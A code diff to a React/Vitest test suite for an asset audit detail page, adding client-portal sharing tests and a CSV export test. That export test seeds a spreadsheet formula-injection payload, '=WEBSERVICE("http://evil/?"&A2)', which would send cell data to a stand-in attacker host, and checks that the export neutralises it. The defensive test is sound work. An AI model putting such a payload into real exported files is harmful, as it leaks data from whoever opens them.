@@ -14,6 +14,7 @@ const h = vi.hoisted(() => ({
   completeAssetAudit: vi.fn(),
   cancelAssetAudit: vi.fn(),
   previewAssetAuditScope: vi.fn(),
+  setAssetAuditPortalShared: vi.fn(),
   listAssets: vi.fn(),
   getAssetTypes: vi.fn(),
   renderQuickAddTicket: vi.fn(),
@@ -32,6 +33,7 @@ vi.mock('../../actions/assetAuditActions', () => ({
   completeAssetAudit: h.completeAssetAudit,
   cancelAssetAudit: h.cancelAssetAudit,
   previewAssetAuditScope: h.previewAssetAuditScope,
+  setAssetAuditPortalShared: h.setAssetAuditPortalShared,
   listAssetAudits: vi.fn(),
 }));
 vi.mock('../../actions/assetActions', () => ({ listAssets: h.listAssets }));
@@ -46,9 +48,14 @@ vi.mock('react-hot-toast', () => ({
 vi.mock('../../context/AssetCrossFeatureContext', () => ({
   useAssetCrossFeature: () => ({ renderQuickAddTicket: h.renderQuickAddTicket }),
 }));
-vi.mock('next/navigation', () => ({ useRouter: () => ({ push: h.push }) }));
+vi.mock('next/navigation', () => ({
+  useRouter: () => ({ push: h.push }),
+  useSearchParams: () => new URLSearchParams(window.location.search),
+}));
 vi.mock('@alga-psa/ui', () => ({ useClientDrawer: () => ({ openClientDrawer: h.openClientDrawer }) }));
 vi.mock('@alga-psa/ui/lib/i18n/client', () => ({
+  useFormatters: () => ({ formatDate: (date: Date) => date.toISOString().slice(0, 10), formatNumber: String, formatCurrency: String }),
+  useOptionalI18n: () => null,
   useTranslation: () => ({
     t: (key: string, options?: any) => {
       const count = typeof options?.count === 'number' ? options.count : null;
@@ -61,9 +68,9 @@ vi.mock('@alga-psa/ui/lib/i18n/client', () => ({
 }));
 vi.mock('@alga-psa/ui/components/BackNav', () => ({
   __esModule: true,
-  default: ({ id, href, children }: any) => (
+  default: ({ id, href, backTo }: any) => (
     <a id={id} href={href}>
-      {children}
+      {backTo}
     </a>
   ),
 }));
@@ -138,7 +145,7 @@ vi.mock('@alga-psa/ui/components/DataTable', () => ({
   },
 }));
 vi.mock('@alga-psa/ui/components/bento', () => ({
-  BentoChip: ({ children }: any) => <span>{children}</span>,
+  BentoChip: ({ id, children }: any) => <span id={id}>{children}</span>,
   BentoLabelValue: ({ id, label, value }: any) => (
     <div id={id}>
       <span>{label}</span>
@@ -226,12 +233,16 @@ beforeEach(() => {
   h.addUnexpectedAuditAsset.mockResolvedValue({ success: true, data: auditPayload() });
   h.completeAssetAudit.mockResolvedValue({ success: true, data: auditPayload({ status: 'completed' }) });
   h.cancelAssetAudit.mockResolvedValue({ success: true, data: auditPayload({ status: 'cancelled' }) });
+  h.setAssetAuditPortalShared.mockResolvedValue({ success: true, data: auditPayload({ status: 'completed' }) });
   h.renderQuickAddTicket.mockImplementation((props: any) => (
     <div id="quick-add-ticket-stub" data-asset={props.assetId} data-title={props.prefilledTitle} />
   ));
 });
 
 afterEach(cleanup);
+
+// A list keeps its filters in the page address, so no test may see those of the one before.
+beforeEach(() => window.history.replaceState(null, '', '/'));
 
 describe('AssetAuditDetail', () => {
   it('heads the run with its scope, counts and who started it', async () => {
@@ -252,9 +263,11 @@ describe('AssetAuditDetail', () => {
     expect(document.getElementById('asset-audit-stat-missing')).toHaveTextContent('remaining');
   });
 
-  // The items table hides what does not fit rather than scrolling, so every
-  // column declares the width it may shrink to instead of losing "Marked at".
-  it.each([1400, 1100])('fits every item column in a %ipx table', async (containerWidth) => {
+  // The items table hides a column that does not fit rather than cut a badge or a date.
+  it.each([
+    [1400, []],
+    [1100, ['marked_at']],
+  ])('fits its item columns in a %ipx table by their keep order', async (containerWidth, hidden) => {
     renderDetail();
     await waitFor(() => expect(h.lastColumns.length).toBeGreaterThan(0));
 
@@ -265,7 +278,8 @@ describe('AssetAuditDetail', () => {
       getColumnLayout(columns, containerWidth),
     );
 
-    expect(visibleColumnIds).toEqual(columns.map((column) => getColumnId(column)));
+    const ids = columns.map((column) => getColumnId(column));
+    expect(ids.filter((columnId) => !visibleColumnIds.includes(columnId))).toEqual(hidden);
   });
 
   it('names a location-less scope', async () => {
@@ -350,7 +364,7 @@ describe('AssetAuditDetail', () => {
     await waitFor(() => expect(document.getElementById('asset-audit-segments-all')).not.toBeNull());
     fireEvent.click(document.getElementById('asset-audit-segments-all')!);
 
-    fireEvent.change(document.getElementById('asset-audit-item-search')!, { target: { value: 'tablet' } });
+    fireEvent.change(document.getElementById('asset-audit-items-search')!, { target: { value: 'tablet' } });
 
     await waitFor(() => expect(document.getElementById('asset-audit-items-table-row-as-3')).not.toBeNull());
     expect(document.getElementById('asset-audit-items-table-row-as-1')).toBeNull();
@@ -452,6 +466,68 @@ describe('AssetAuditDetail', () => {
     expect(document.getElementById('asset-audit-export-button')).not.toBeNull();
   });
 
+  // Sharing a completed run is what puts it in front of the client's contacts,
+  // so it is offered only on a closed run and only to a user who may write.
+  it('offers portal sharing only on a completed run', async () => {
+    renderDetail();
+    await waitFor(() => expect(document.getElementById('asset-audit-header')).not.toBeNull());
+    expect(document.getElementById('asset-audit-portal-share-button')).toBeNull();
+    expect(document.getElementById('asset-audit-portal-shared-at')).toHaveTextContent('Not shared');
+
+    cleanup();
+    h.getAssetAudit.mockResolvedValue({
+      success: true,
+      data: auditPayload({ status: 'completed', completed_at: '2026-03-02T13:00:00.000Z' }),
+    });
+    renderDetail();
+
+    await waitFor(() => expect(document.getElementById('asset-audit-portal-share-button')).not.toBeNull());
+    expect(document.getElementById('asset-audit-portal-share-button')).toHaveTextContent('Share with client portal');
+    expect(document.getElementById('asset-audit-portal-shared-chip')).toBeNull();
+  });
+
+  it('shares and un-shares through the same switch, and says which it is', async () => {
+    h.getAssetAudit.mockResolvedValue({
+      success: true,
+      data: auditPayload({ status: 'completed', completed_at: '2026-03-02T13:00:00.000Z' }),
+    });
+    renderDetail();
+
+    await waitFor(() => expect(document.getElementById('asset-audit-portal-share-button')).not.toBeNull());
+    fireEvent.click(document.getElementById('asset-audit-portal-share-button')!);
+    await waitFor(() => expect(h.setAssetAuditPortalShared).toHaveBeenCalledWith('au-1', true));
+
+    cleanup();
+    h.getAssetAudit.mockResolvedValue({
+      success: true,
+      data: auditPayload({
+        status: 'completed',
+        completed_at: '2026-03-02T13:00:00.000Z',
+        portal_shared_at: '2026-03-03T09:00:00.000Z',
+      }),
+    });
+    renderDetail();
+
+    await waitFor(() => expect(document.getElementById('asset-audit-portal-shared-chip')).not.toBeNull());
+    expect(document.getElementById('asset-audit-portal-share-button')).toHaveTextContent('Stop sharing with client');
+    expect(document.getElementById('asset-audit-portal-shared-at')).toHaveTextContent('Shared on');
+
+    fireEvent.click(document.getElementById('asset-audit-portal-share-button')!);
+    await waitFor(() => expect(h.setAssetAuditPortalShared).toHaveBeenLastCalledWith('au-1', false));
+  });
+
+  it('withholds the share switch from a user without asset:update', async () => {
+    h.previewAssetAuditScope.mockResolvedValue({ permissionError: 'Permission denied: Cannot update asset audits' });
+    h.getAssetAudit.mockResolvedValue({
+      success: true,
+      data: auditPayload({ status: 'completed', completed_at: '2026-03-02T13:00:00.000Z' }),
+    });
+    renderDetail();
+
+    await waitFor(() => expect(document.getElementById('asset-audit-header')).not.toBeNull());
+    expect(document.getElementById('asset-audit-portal-share-button')).toBeNull();
+  });
+
   it('hides the write affordances from a user without asset:update', async () => {
     h.previewAssetAuditScope.mockResolvedValue({ permissionError: 'Permission denied: Cannot update asset audits' });
     renderDetail();
@@ -532,12 +608,59 @@ describe('AssetAuditDetail', () => {
     }
   });
 
+  it('neutralises spreadsheet formulas in the exported CSV', async () => {
+    h.getAssetAudit.mockResolvedValue({
+      success: true,
+      data: auditPayload({
+        items: [
+          item({
+            asset_name: '=WEBSERVICE("http://evil/?"&A2)',
+            serial_number: '@SN-1',
+            asset_tag: '+TAG',
+            marked_by_name: '-Mallory',
+          }),
+        ],
+      }),
+    });
+    let blob: Blob | null = null;
+    (URL as any).createObjectURL = vi.fn((value: Blob) => {
+      blob = value;
+      return 'blob:audit';
+    });
+    (URL as any).revokeObjectURL = vi.fn();
+    const clickSpy = vi.spyOn(HTMLAnchorElement.prototype, 'click').mockImplementation(() => {});
+
+    try {
+      renderDetail();
+      await waitFor(() => expect(document.getElementById('asset-audit-export-button')).not.toBeNull());
+      fireEvent.click(document.getElementById('asset-audit-export-button')!);
+
+      expect(blob).not.toBeNull();
+      const csv = await new Promise<string>((resolve, reject) => {
+        const reader = new FileReader();
+        reader.onload = () => resolve(String(reader.result));
+        reader.onerror = () => reject(reader.error);
+        reader.readAsText(blob!);
+      });
+      const [, dataRow] = csv.replace(/^\uFEFF/, '').split('\r\n');
+      // The formula is quoted (it holds quotes and a comma-free `&`) and led by a single quote.
+      expect(dataRow).toContain(`"'=WEBSERVICE(""http://evil/?""&A2)"`);
+      expect(dataRow).toContain(`'@SN-1 / +TAG`);
+      expect(dataRow).toContain(`'-Mallory`);
+      expect(csv).not.toMatch(/(^|,|")=WEBSERVICE/);
+      expect(csv).not.toMatch(/,"?@SN-1/);
+      expect(csv).not.toMatch(/,"?-Mallory/);
+    } finally {
+      clickSpy.mockRestore();
+    }
+  });
+
   it('says there is nothing to export instead of downloading an empty file', async () => {
     const createObjectURL = vi.fn(() => 'blob:audit');
     (URL as any).createObjectURL = createObjectURL;
     renderDetail();
     await waitFor(() => expect(document.getElementById('asset-audit-segments-all')).not.toBeNull());
-    fireEvent.change(document.getElementById('asset-audit-item-search')!, { target: { value: 'nothing here' } });
+    fireEvent.change(document.getElementById('asset-audit-items-search')!, { target: { value: 'nothing here' } });
 
     fireEvent.click(document.getElementById('asset-audit-export-button')!);
 
@@ -551,7 +674,7 @@ describe('AssetAuditDetail', () => {
     await waitFor(() => expect(document.getElementById('asset-audit-back-button')).not.toBeNull());
     const back = document.getElementById('asset-audit-back-button')!;
     expect(back).toHaveAttribute('href', '/msp/assets/audits');
-    expect(back).toHaveTextContent('Site audits');
+    expect(back).toHaveTextContent('siteAudits');
   });
 
   it('opens the client in a drawer instead of leaving the run', async () => {
